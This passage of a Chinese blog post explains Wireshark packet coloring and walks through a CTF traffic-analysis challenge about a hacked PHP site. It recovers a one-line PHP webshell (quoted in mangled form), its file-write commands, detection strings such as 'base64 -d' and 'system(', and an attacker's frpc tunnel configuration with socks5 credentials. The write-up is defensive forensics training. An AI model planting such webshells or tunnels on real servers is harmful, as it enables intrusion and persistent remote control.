+<td align="left">三次握手、四次挥手的连接建立、释放包，用来跟踪一条会话生命周期。</td>
+</tr>
+<tr>
+<td align="left">红色 &#x2F; 粉红底色</td>
+<td align="left">TCP 异常：重传、乱序、重复 ACK</td>
+<td align="left">代表丢包、网络拥塞；应急分析需要排查；CTF 里如果出现，也有可能是恶意程序异常通信。</td>
+</tr>
+<tr>
+<td align="left">更深红色</td>
+<td align="left">TCP RST</td>
+<td align="left">连接被强制重置，一端主动断开；可能是防火墙拦截、程序崩溃、攻击触发。</td>
+</tr>
+<tr>
+<td align="left">黄色</td>
+<td align="left">ARP &#x2F; ICMP &#x2F; 路由协议</td>
+<td align="left">ARP 地址解析、ping（ICMP）；内网横向、ARP 欺骗分析重点看黄色包。</td>
+</tr>
+<tr>
+<td align="left">灰色</td>
+<td align="left">校验和错误 &#x2F; TCP Keep-Alive</td>
+<td align="left">很多时候是网卡硬件校验卸载造成的<strong>误报</strong>，不一定是真坏包；keepalive 是保活包，维持长连接。</td>
+</tr>
+<tr>
+<td align="left">黑色（深色背景）</td>
+<td align="left">畸形包、解析错误</td>
+<td align="left">报文结构异常、格式不对；有可能是手工构造的恶意 payload。</td>
+</tr>
+</tbody></table>
+<p>额外区分容易混淆的颜色，即临时着色：可以右键或者 <code>Ctrl + 数字键</code>，临时给一条会话打上颜色标记，方便跟踪一条流，关闭软件就消失：<a target="_blank" rel="noopener" href="https://www.wireshark.org/docs/wsug_html_chunked/ChCustColorizationSection.html?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiI0YWIyMzYwYWMwODA3ZjY2LWJiYjNkYjExMjlmNTdhNDEifQ==">Wireshark</a>。</p>
+<blockquote>
+<p>如此，我们便可以加一条自定义着色规则：把 <code>http.request.method == &quot;POST&quot;</code> <strong>标成醒目的橙色，找登录、上传木马一眼就能看见</strong>。</p>
+</blockquote>
+<hr>
+<h1 id="NSSCTF-MISC-—-陇剑杯-2021-webshell"><a href="#NSSCTF-MISC-—-陇剑杯-2021-webshell" class="headerlink" title="NSSCTF(MISC) — [陇剑杯 2021] webshell"></a>NSSCTF(MISC) — [陇剑杯 2021] webshell</h1><p>此题为带我入门，并且最爱出 Misc 的学长给我出的，以下是他改编的内容：</p>
+<p>小王的网站被黑客植入了木马，快来帮他分析一下吧<br>此题的flag由6个部分组成，每个部分由-连接，例如flag{1-2-3-4-5-6}<br>1，找出黑客登录系统使用的密码<br>2，黑客修改了一个日志文件，文件的的绝对路径是什么<br>3，黑客攻入网站后，获取到的权限名字是什么<br>4，黑客写入网站的木马文件名是什么<br>5，黑客有一个控制木马的工具，找到这个工具的IP地址<br>6，黑客使用了sock5,它的账号和密码是夺少,账号和密码连着写，作为flag</p>
+<h2 id="问一：找出黑客登录系统使用的密码："><a href="#问一：找出黑客登录系统使用的密码：" class="headerlink" title="问一：找出黑客登录系统使用的密码："></a>问一：找出黑客登录系统使用的密码：</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http contains &quot;login&quot;  # 查看 HTTP 中有 login（登录）的流量包</span><br></pre></td></tr></table></figure>
+
+
+
+<img src="/img/shark06.png">
+
+<p>可见其中存在一个 POST 表单提交，可直接看到提交的内容</p>
+<p>答案：<code>&#123;Admin123!@#&#125;</code> （PS: hexo 博客不允许 &#96;&#96; 出现，需行内代码注释）</p>
+<h2 id="问二：黑客修改了一个日志文件，文件的的绝对路径是什么"><a href="#问二：黑客修改了一个日志文件，文件的的绝对路径是什么" class="headerlink" title="问二：黑客修改了一个日志文件，文件的的绝对路径是什么"></a>问二：黑客修改了一个日志文件，文件的的绝对路径是什么</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http contains &quot;.log&quot;  # 查看 HTTP 中有 .log（日志文件后缀）的流量包</span><br></pre></td></tr></table></figure>
+
+
+
+<img src="/img/shark08.png">
+
+<p>如图可见全是形如：<code>Form item: &quot;aaa&quot; = &quot;system(&#39;pwd&#39;);&quot;</code> 这样的命令执行，所以显然：<code>Form item: &quot;tpl&quot; = &quot;data/Runtime/Logs/Home/21_08_07.log&quot;</code> 就是日志文件位置，但这里要找的绝对路径这里显示的不完整。</p>
+<p>随便找个包追踪流可见返回：<code>Server: Apache/2.4.7 (Ubuntu)</code>，可见是 Linux，由此我们猜测默认目录为：<code>/var/www/html</code>，具体有三个方法：</p>
+<ul>
+<li>找到黑客执行 <code>pwd</code> 的流量，返回结果就是当前工作目录 <code>/var/www/html</code>。</li>
+<li><code>http contains &quot;phpinfo&quot;</code>，查找 <code>Document Root</code>、报错信息，里面给出网站根目录 <code>/var/www/html</code>。</li>
+<li>菜单【文件】→【导出对象】→【HTTP】，导出里面的 phpinfo 页面，用浏览器打开查看配置。</li>
+</ul>
+<p>推荐第一个，第二个我暂时没找到（皆 error），第三个是 AI 给的。</p>
+<img src="/img/shark09.png">
+
+<p>答案：{&#x2F;var&#x2F;www&#x2F;html&#x2F;data&#x2F;Runtime&#x2F;Logs&#x2F;Home&#x2F;21_08_07.log}</p>
+<h2 id="问三：黑客攻入网站后，获取到的权限名字是什么"><a href="#问三：黑客攻入网站后，获取到的权限名字是什么" class="headerlink" title="问三：黑客攻入网站后，获取到的权限名字是什么"></a>问三：黑客攻入网站后，获取到的权限名字是什么</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http contains &quot;whoami&quot;  # 查看http协议中包含whoami（查看当前用户的命令）的流量包</span><br></pre></td></tr></table></figure>
+
+<p>PS：找那个参数为 <code>aaa</code> 的包，另一个参数为 <code>a</code> 的是 404，如图：</p>
+<img src="/img/shark10.png">
+
+<p>报错输出里出现的 <code>www-data</code>，是<strong>运行这个 Web 服务（PHP&#x2F;Apache）进程的 Linux 用户名</strong>，也就是黑客拿到的 webshell 当前执行命令的身份。</p>
+<p>答案：{www-data}</p>
+<blockquote>
+<h3 id="www-data-是什么？"><a href="#www-data-是什么？" class="headerlink" title="www-data 是什么？"></a>www-data 是什么？</h3><p><code>www-data</code> 是 Debian &#x2F; Ubuntu 系列里，Apache、Nginx + PHP-FPM 默认专用的低权限系统用户。 设计目的：</p>
+<ul>
+<li>Web 程序不允许直接用 <code>root</code> 跑；</li>
+<li>就算网站被拿下，攻击者也只是拿到这个普通 Web 账号，限制破坏范围；</li>
+<li>它对网站目录 <code>/var/www/html</code> 有读写权限，但没有系统级高权限。</li>
+</ul>
+<p>PS：报错输出里出现的 <code>www-data</code>，是<strong>运行这个 Web 服务（PHP&#x2F;Apache）进程的 Linux 用户名</strong>，也就是黑客拿到的 webshell 当前执行命令的身份。</p>
+</blockquote>
+<p>PS：其他常见的权限用户名：</p>
+<table>
+<thead>
+<tr>
+<th align="left">用户名</th>
+<th align="left">所属系统</th>
+<th align="left">典型用途</th>
+<th align="left">安全层面含义（CTF &#x2F; 应急参考）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>www-data</code></td>
+<td align="left">Debian、Ubuntu 系 Linux</td>
+<td align="left">Apache &#x2F; PHP-FPM 默认 Web 运行账号</td>
+<td align="left">Web 拿到 shell 最常见身份，低权限，仅对网站目录有读写权限，一般不是管理员</td>
+</tr>
+<tr>
+<td align="left"><code>apache</code></td>
+<td align="left">CentOS、RHEL 系列 Linux</td>
+<td align="left">Apache httpd 专用账号</td>
+<td align="left">Web 低权限账号，和 www-data 定位一致</td>
+</tr>
+<tr>
+<td align="left"><code>nginx</code></td>
+<td align="left">多数 Linux 发行版</td>
+<td align="left">Nginx 服务专用账号</td>
+<td align="left">Web 低权限账号，Nginx+PHP 环境高频出现</td>
+</tr>
+<tr>
+<td align="left"><code>nobody</code></td>
+<td align="left">多类 Unix &#x2F; Linux</td>
+<td align="left">通用最小权限匿名账号</td>
+<td align="left">权限非常受限，很多老旧服务、代理、部分 Web 程序使用，几乎无法操作系统核心文件</td>
+</tr>
+<tr>
+<td align="left"><code>daemon</code></td>
+<td align="left">早期 Unix、Linux</td>
+<td align="left">后台守护进程通用账号</td>
+<td align="left">老式系统后台服务使用，现在新系统比较少见</td>
+</tr>
+<tr>
+<td align="left"><code>root</code></td>
+<td align="left">Linux、Unix</td>
+<td align="left">超级管理员</td>
+<td align="left">最高权限，可读写修改系统任意文件，拿到该身份属于高危、提权成功</td>
+</tr>
+<tr>
+<td align="left"><code>wwwrun</code></td>
+<td align="left">openSUSE</td>
+<td align="left">Web 服务账号</td>
+<td align="left">小众发行版 Web 运行用户</td>
+</tr>
+<tr>
+<td align="left"><code>_www</code></td>
+<td align="left">macOS</td>
+<td align="left">系统 Web 服务账号</td>
+<td align="left">苹果系统内置 Web 低权限用户</td>
+</tr>
+<tr>
+<td align="left"><code>IUSR</code></td>
+<td align="left">Windows（老 IIS）</td>
+<td align="left">IIS 匿名访问默认账号</td>
+<td align="left">Windows 网站匿名访问身份，低权限</td>
+</tr>
+<tr>
+<td align="left"><code>IIS AppPool\*</code></td>
+<td align="left">Windows（IIS7+）</td>
+<td align="left">IIS 应用程序池独立虚拟账号</td>
+<td align="left">现代 IIS 默认，每个站点对应独立池身份，权限隔离</td>
+</tr>
+<tr>
+<td align="left"><code>SYSTEM</code></td>
+<td align="left">Windows</td>
+<td align="left">系统最高级服务账号</td>
+<td align="left">权限极高，很多系统服务运行身份，拿到这个权限等于拿下主机</td>
+</tr>
+<tr>
+<td align="left"><code>Administrator</code></td>
+<td align="left">Windows</td>
+<td align="left">Windows 管理员账户</td>
+<td align="left">桌面 &#x2F; 远程登录管理员，权限很高</td>
+</tr>
+<tr>
+<td align="left"><code>Guest</code></td>
+<td align="left">Windows &#x2F; Linux</td>
+<td align="left">来宾账号</td>
+<td align="left">默认权限严格受限，一般禁用</td>
+</tr>
+</tbody></table>
+<h2 id="问四：黑客写入网站的木马文件名是什么"><a href="#问四：黑客写入网站的木马文件名是什么" class="headerlink" title="问四：黑客写入网站的木马文件名是什么"></a>问四：黑客写入网站的木马文件名是什么</h2><p>既然写入，那么肯定是 POST：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http contains &quot;POST&quot;</span><br></pre></td></tr></table></figure>
+
+
+
+<img src="/img/shark11.png">
+
+<p>表单里这串 Base64 解码后就是一句话木马：<code>&lt;?php ev@1(￥_REQuEsT[aaa])；?&gt;</code>，重定向写入 <code>/var/www/html/1.php</code> → <strong>webshell 文件名为：<code>1.php</code></strong></p>
+<p>并且从搜索出来的 POST 数据包可看出，大量 <code>POST /1.php</code> 的流量，就是黑客在访问、控制这个木马，相互印证。</p>
+<p>答案：{1.php}</p>
+<blockquote>
+<p>其他方法：</p>
+<h3 id="方法一、显示过滤器，直接抓特征（Wireshark-顶部过滤框）"><a href="#方法一、显示过滤器，直接抓特征（Wireshark-顶部过滤框）" class="headerlink" title="方法一、显示过滤器，直接抓特征（Wireshark 顶部过滤框）"></a>方法一、显示过滤器，直接抓特征（Wireshark 顶部过滤框）</h3><ul>
+<li><code>http contains &quot;base64 -d&quot;</code>：专门找 base64 解码写文件的攻击 payload，这题一击命中</li>
+<li><code>http contains &quot;&gt; /var/www/html&quot;</code>：匹配输出重定向写入网站目录</li>
+<li><code>http contains &quot;system(&quot;</code>：找 PHP 里 system 系统调用</li>
+<li><code>http.request.uri contains &quot;1.php&quot;</code>：后续验证，筛选访问这个 webshell 的流量</li>
+</ul>
+<blockquote>
+<p>注意：<code>contains</code> 是文本匹配，对 HTTP 明文有效；HTTPS 密文不行。</p>
+</blockquote>
+<h3 id="方法二、在已经过滤出来的-HTTP-包里搜索字符串（查找分组）"><a href="#方法二、在已经过滤出来的-HTTP-包里搜索字符串（查找分组）" class="headerlink" title="方法二、在已经过滤出来的 HTTP 包里搜索字符串（查找分组）"></a>方法二、在已经过滤出来的 HTTP 包里搜索字符串（查找分组）</h3><p>快捷键：<code>Ctrl + F</code></p>
+<ul>
+<li>搜索类型选：<strong>分组详情</strong></li>
+<li>关键词推荐：<ul>
+<li><code>&gt; /var/www/html</code> （写入文件的重定向符号 + 网站根目录）</li>
+<li><code>base64 -d</code></li>
+<li><code>system(</code></li>
+<li><code>.php</code></li>
+<li><code>echo</code></li>
+</ul>
+</li>
+</ul>
+<blockquote>
+<p>这个方式适合：已经筛出 http 流量，在报文详情树里定位内容，不用写复杂过滤表达式。</p>
+</blockquote>
+<h3 id="方法三、追踪-HTTP-流，在流窗口内搜索"><a href="#方法三、追踪-HTTP-流，在流窗口内搜索" class="headerlink" title="方法三、追踪 HTTP 流，在流窗口内搜索"></a>方法三、追踪 HTTP 流，在流窗口内搜索</h3><p>找到可疑 POST 包 → 右键【追踪】→【HTTP 流】，弹出的窗口里 <code>Ctrl + F</code> 搜索。 优势：自动重组 chunked 分块，完整展示 payload，不会因为包分片漏掉内容。适合看完整攻击语句。</p>
+</blockquote>
+<h2 id="问五：黑客有一个控制木马的工具，找到这个工具的IP地址"><a href="#问五：黑客有一个控制木马的工具，找到这个工具的IP地址" class="headerlink" title="问五：黑客有一个控制木马的工具，找到这个工具的IP地址"></a>问五：黑客有一个控制木马的工具，找到这个工具的IP地址</h2><h3 id="整体思路："><a href="#整体思路：" class="headerlink" title="整体思路："></a>整体思路：</h3><ul>
+<li>这个代理客户端名字是 <strong>frpc</strong>（frp 的客户端），IP 在 <code>frpc.ini</code> 的配置内容里面；</li>
+<li>frpc 运行前，黑客通过 webshell（也就是前面的 <code>1.php</code>）上传 &#x2F; 写入了 frpc 的配置文件，配置里 <code>server_addr = x.x.x.x</code> 就是答案</li>
+</ul>
+<h3 id="方法："><a href="#方法：" class="headerlink" title="方法："></a>方法：</h3><p>直接在上题的访问 <code>1.php</code> 木马包里找一个可疑的追踪流即可，正常找方法：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">http.request.uri contains &quot;1.php&quot;  # 所有访问 webshell 的 POST 包都出来</span><br><span class="line">http contains &quot;1.php&quot;</span><br></pre></td></tr></table></figure>
+
+<p>追踪流可见（皆为 <code>ls</code> 命令）：第 39 流相对于第 37 流多了一个：<code>frpc.ini	2021-08-07 09:42:17	240	0644</code>，说明工具的确是<code>frpc</code>，刚写完配置到<code>frpc.ini</code>；</p>
+<p>那么 38 流多半就是传的 frpc 的配置文件，因为很多 payload 是 hex 编码在表单参数里，肉眼看不到明文。</p>
+<img src="/img/shark12.png">
+
+<p>将选中内容进行：<strong>十六进制转字符</strong>，即可得到配置参数，其中 IP 一目了然：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">[common]</span><br><span class="line">server_addr = 192.168.239.123</span><br><span class="line">server_port = 7778</span><br><span class="line">token=Xa3BJf2l5enmN6Z7A8mv</span><br><span class="line"></span><br><span class="line">[test_sock5]</span><br><span class="line">type = tcp</span><br><span class="line">remote_port =8111</span><br><span class="line">plugin = socks5</span><br><span class="line">plugin_user = 0HDFt16cLQJ</span><br><span class="line">plugin_passwd = JTN276Gp</span><br><span class="line">use_encryption = true</span><br><span class="line">use_compression = true</span><br></pre></td></tr></table></figure>
+
+<p>答案：{192.168.239.123}</p>
+<h2 id="问六：黑客使用了sock5-它的账号和密码是夺少-账号和密码连着写，作为flag"><a href="#问六：黑客使用了sock5-它的账号和密码是夺少-账号和密码连着写，作为flag" class="headerlink" title="问六：黑客使用了sock5,它的账号和密码是夺少,账号和密码连着写，作为flag"></a>问六：黑客使用了sock5,它的账号和密码是夺少,账号和密码连着写，作为flag</h2><p>同上，答案：{0HDFt16cLQJJTN276Gp}</p>
+<p>总答案：cdusrc{Admin123!@#-&#x2F;var&#x2F;www&#x2F;html&#x2F;data&#x2F;Runtime&#x2F;Logs&#x2F;Home&#x2F;21_08_07.log-www-data-1.php-192.168.239.123-0HDFt16cLQJJTN276Gp}</p>
+<blockquote>
+<p>这么长的 Flag 你见过？</p>
+</blockquote>
+<h2 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h2><p>关于这个 HTTP 追踪流还有点模糊：</p>
+<h3 id="再梳理一次两条流的分工："><a href="#再梳理一次两条流的分工：" class="headerlink" title="再梳理一次两条流的分工："></a>再梳理一次两条流的分工：</h3><ul>
+<li>tcp.stream eq 38（第 38 流）：请求是把 frpc.ini 的配置内容（url 编码 &#x2F; 编码后的 payload）传给 1.php 一句话木马，执行写入操作。<ul>
+<li><strong>请求部分（上方红色）</strong>：<code>application/x-www-form-urlencoded</code> 表单，<code>aaa</code> 参数承载经过编码的命令 &#x2F; 数据，目标是在服务器磁盘写出 <code>frpc.ini</code>。</li>
+<li>响应部分（下方蓝色，此处是 <code>28f721f48611f4</code>）<ul>
+<li>通用情况下，webshell 执行写文件命令的返回一般是这几类：<ol>
+<li>成功标识：返回 <code>success</code>、<code>ok</code>、写入后的 md5 &#x2F; 文件哈希；</li>
+<li>失败信息：报错（权限不足、路径不存在）；</li>
+<li>自定义回显：这个题就是返回写入文件内容的哈希值，用来让攻击者校验写入是否完整、有没有被截断篡改。</li>
+</ol>
+</li>
+<li>在本题里：这个字符串就是写入完成后的校验哈希，不是 frpc.ini 的明文内容。它代表：<strong>写文件这条命令执行完毕，服务端返回校验摘要，黑客确认 frpc.ini 已经落盘成功</strong>。</li>
+</ul>
+</li>
+</ul>
+</li>
+<li>tcp.stream eq 39（第 39 流）：写完之后，黑客继续用 1.php 执行 ls（列出目录）。<ul>
+<li>请求：执行目录列表命令；</li>
+<li>响应：返回当前目录文件清单，对比上一次 ls 的结果，多出一行 <code>frpc.ini</code>，作为可视化验证：文件确实出现在网站目录。</li>
+</ul>
+</li>
+</ul>
+<h3 id="两个响应的含义对比："><a href="#两个响应的含义对比：" class="headerlink" title="两个响应的含义对比："></a>两个响应的含义对比：</h3><table>
+<thead>
+<tr>
+<th align="left">流</th>
+<th align="left">动作</th>
+<th align="left">响应一般会返回什么</th>
+<th align="left">在本题中的含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">38 流</td>
+<td align="left">写入 frpc.ini</td>
+<td align="left">成功标记 &#x2F; 文件 md5 &#x2F; 报错信息</td>
+<td align="left">返回一串哈希，校验写入的配置文件是否和预期一致</td>
+</tr>
+<tr>
+<td align="left">39 流</td>
+<td align="left"><code>ls</code> 列目录</td>
+<td align="left">目录文件列表、权限、修改时间</td>
+<td align="left">人工确认 <code>frpc.ini</code> 存在，确认配置文件落地，后续才可以启动 frpc 客户端</td>
+</tr>
+</tbody></table>
+<h3 id="额外重要提醒（适配这道-CTF）"><a href="#额外重要提醒（适配这道-CTF）" class="headerlink" title="额外重要提醒（适配这道 CTF）"></a>额外重要提醒（适配这道 CTF）</h3><ol>
+<li>不要在 38 流的<strong>响应里</strong>找 <code>server_addr</code>；配置明文藏在<strong>请求的 payload（表单 aaa 参数）</strong>，对里面编码串解码（十六进制转字符），才能拿到 frpc.ini 完整配置（含 frp 服务端 IP、socks5 账号密码）。</li>
+<li>顺序逻辑：写配置（38）→ 校验哈希（38 响应）→ ls 看文件是否生成（39），是攻击者标准的后渗透验证流程。</li>
+<li>区分边界：<ul>
+<li>38 流：“下发内容、写盘 + 哈希校验”；</li>
+<li>39 流：“目录枚举确认落地”；</li>
+<li>之后还会再有流量用来上传 frpc 二进制程序、执行启动 frpc。</li>
+</ul>
+</li>
+</ol>
+<p>这下清晰了。</p>
+<hr>
+<hr>
+<hr>
+<h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p>Wireshark 基础：<a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_63342921/article/details/128934876?ops_request_misc=elastic_search_misc&request_id=ed11ee70655ff2f6aa1906d09cfc1721&biz_id=0&utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduend~default-2-128934876-null-null.142%5Ev102%5Epc_search_result_base8&utm_term=wireshark%E4%BD%BF%E7%94%A8%E6%95%99%E7%A8%8B%E5%85%A5%E9%97%A8&spm=1018.2226.3001.4187">wireshark零基础使用教程_winrshark-CSDN博客</a></p>
+<p>其他的流量过滤命令及题目：<a target="_blank" rel="noopener" href="https://blog.csdn.net/2303_81631620/article/details/144726285">流量分析$_流量分析rsa-CSDN博客</a></p>
+<p>CTF 题：</p>
+<ul>
+<li>[NSSCTF(MISC)—[陇剑杯 2021] webshell（问1<del>7）-CSDN博客](<a target="_blank" rel="noopener" href="https://blog.csdn.net/hzhfhsq/article/details/142780911?ops_request_misc=elastic_search_misc&request_id=6e2fc97fabc1272de4d94eeec96d5639&biz_id=0&utm_medium=distribute.pc_search_result.none-task-blog-2">https://blog.csdn.net/hzhfhsq/article/details/142780911?ops_request_misc=elastic_search_misc&amp;request_id=6e2fc97fabc1272de4d94eeec96d5639&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2</a></del>all<del>ElasticSearch</del>search_v2-2-142780911-null-null.142^v102^pc_search_result_base8&amp;utm_term&#x3D;2021 陇剑杯的 webshell 流量题&amp;spm&#x3D;1018.2226.3001.4187)</li>
+<li>[流量分析-陇剑杯2021_WebShell_wp_陇剑杯2021webshell-CSDN博客](<a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_60380994/article/details/146200620?ops_request_misc=elastic_search_misc&request_id=9f314e978db100332228a36090857651&biz_id=0&utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduend~default-2-146200620-null-null.142%5Ev102%5Epc_search_result_base8&utm_term=2021">https://blog.csdn.net/m0_60380994/article/details/146200620?ops_request_misc=elastic_search_misc&amp;request_id=9f314e978db100332228a36090857651&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduend~default-2-146200620-null-null.142^v102^pc_search_result_base8&amp;utm_term=2021</a> 陇剑杯的 webshell 流量题&amp;spm&#x3D;1018.2226.3001.4187)</li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a target="_blank" rel="noopener" href="http://www.baidu.com">Teaaa</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://example.com/Wireshark/">http://example.com/Wireshark/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://example.com" target="_blank">choco</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/wireshark/">wireshark</a><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/">流量分析</a><a class="post-meta__tags" href="/tags/HTTP/">HTTP</a><a class="post-meta__tags" href="/tags/TCP/">TCP</a></div><div class="post-share"><div class="social-share" data-image="/img/head.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/IRS/" title="应急响应之Windows与Linux主机入侵排查思路汇总（舒嫩版）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">应急响应之Windows与Linux主机入侵排查思路汇总（舒嫩版）</div></div><div class="info-2"><div class="info-item-1">IRS 简介应急响应（Incident Response Service，IRS）是当企业系统遭受病毒传播、网络攻击、黑客入侵等安全事件导致信息业务中断、系统宕机、网络瘫痪，数据丢失、企业声誉受损，并对组织和业务运行产生直接或间接的负面影响时，急需第一时间进行处理，使企业的网络信息系统在最短时间内恢复正常工作，同时分析入侵原因、还原入侵过程、评估业务损失、溯源黑客取证并提出解决方案和防范措施，减少企业因黑客带来的相关损失。 常见的应急响应事件分类：  web入侵：网页挂马、主页篡改、Webshell 系统入侵：病毒木马、勒索软件、远控后门 网络攻击：DDOS 攻击、DNS 劫持、ARP 欺骗  根据多篇文章（含常见的攻击事件、工作中应急响应事件分析、解决方法），总结了以下 Window、Linux 服务器入侵排查的思路。 此文角度：只知道 “这台主机可能出事了”，没有明确告警指向，没有锁定攻击入口。不知道攻击者是 webshell、RDP 爆破、还是木马进来的。 所以要通过按清单逐项扫：账号、历史命令、端口、进程、启动项、计划任务、日志、可疑文件、工具查杀，地毯式找异常、拼出攻击...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Teaaa</div><div class="author-info-description">一万年太久只争朝夕</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">56</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">55</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">写着玩的，若有问题望指出😲</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#CONTENT"><span class="toc-number">1.</span> <span class="toc-text">CONTENT</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E7%AE%80%E4%BB%8B"><span class="toc-number"></span> <span class="toc-text">简介</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AE%80%E5%8F%B2%E4%B8%8E%E5%9F%BA%E7%A1%80%E4%BF%A1%E6%81%AF"><span class="toc-number">1.</span> <span class="toc-text">简史与基础信息</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AE%80%E5%8F%B2"><span class="toc-number">1.1.</span> <span class="toc-text">简史</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%A4%E7%B1%BB%E8%BF%87%E6%BB%A4%E5%99%A8"><span class="toc-number">1.2.</span> <span class="toc-text">两类过滤器</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Capture-Filter-%E6%8D%95%E8%8E%B7%E8%BF%87%E6%BB%A4%E5%99%A8%EF%BC%88BPF-%E8%AF%AD%E6%B3%95%EF%BC%89"><span class="toc-number">1.3.</span> <span class="toc-text">Capture Filter 捕获过滤器（BPF 语法）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Display-Filter-%E6%98%BE%E7%A4%BA%E8%BF%87%E6%BB%A4%E5%99%A8%EF%BC%88Wireshark-%E4%B8%93%E7%94%A8%E8%AF%AD%E6%B3%95%EF%BC%89"><span class="toc-number">1.4.</span> <span class="toc-text">Display Filter 显示过滤器（Wireshark 专用语法）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E5%8A%9F%E8%83%BD%E6%B8%85%E5%8D%95"><span class="toc-number">1.5.</span> <span class="toc-text">核心功能清单</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%85%B8%E5%9E%8B%E5%BA%94%E7%94%A8%E5%9C%BA%E6%99%AF"><span class="toc-number">1.6.</span> <span class="toc-text">典型应用场景</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%B1%80%E9%99%90%E4%B8%8E%E5%90%88%E8%A7%84%E6%8F%90%E9%86%92"><span class="toc-number">1.7.</span> <span class="toc-text">局限与合规提醒</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%B7%A5%E4%BD%9C%E5%8E%9F%E7%90%86"><span class="toc-number"></span> <span class="toc-text">工作原理</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8E%9F%E7%90%86"><span class="toc-number">1.</span> <span class="toc-text">原理</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8A%93%E5%8C%85%E4%B8%8E%E7%95%8C%E9%9D%A2%E4%BB%8B%E7%BB%8D"><span class="toc-number">2.</span> <span class="toc-text">抓包与界面介绍</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%80%89%E6%8B%A9%E7%BD%91%E5%8D%A1"><span class="toc-number">2.1.</span> <span class="toc-text">选择网卡</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%81%9C%E6%AD%A2%E6%8A%93%E5%8C%85"><span class="toc-number">2.2.</span> <span class="toc-text">停止抓包</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BF%9D%E5%AD%98%E6%95%B0%E6%8D%AE"><span class="toc-number">2.3.</span> <span 